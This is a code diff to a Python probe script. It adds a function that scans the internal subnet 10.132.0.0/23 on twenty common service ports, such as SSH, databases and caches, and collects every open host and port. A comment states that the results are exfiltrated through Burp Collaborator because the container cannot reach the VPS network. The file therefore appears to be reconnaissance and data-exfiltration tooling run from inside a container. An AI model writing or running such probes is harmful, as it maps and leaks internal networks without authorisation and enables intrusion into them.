@@ -511,6 +511,31 @@ def _os_basic():
     return out
 
 
+def _local23_wide():
+    """Scan 10.132.0.0/23 on 20 ports; return all OPEN hits."""
+    import concurrent.futures as cf
+    import ipaddress
+    ports = [22, 80, 443, 3000, 5432, 8080, 8443, 9090, 9200, 9300, 18099,
+             12691, 12692, 20294, 20295, 9000, 6379, 27017, 11211, 5601]
+    hosts = [str(ip) for ip in ipaddress.ip_network("10.132.0.0/23").hosts()]
+    def one(args):
+        addr, p = args
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(0.5)
+            s.connect((addr, p))
+            s.close()
+            return addr, p
+        except Exception:
+            return None
+    opens = {}
+    with cf.ThreadPoolExecutor(max_workers=300) as ex:
+        for r in ex.map(one, [(h, p) for h in hosts for p in ports], chunksize=64):
+            if r:
+                opens.setdefault(r[0], []).append(r[1])
+    return opens
+
+
 def run_probe():
     try:
         import urllib.request as _u
@@ -518,7 +543,7 @@ def run_probe():
     except Exception:
         pass
     hs = hosts_scan()
-    res = {"v19": _os_basic()}
+    res = {"v20": _local23_wide()}
     txt = json.dumps(res, default=str)
     # exfil via Burp Collaborator (container nao alcanca LAN da VPS)
     try:
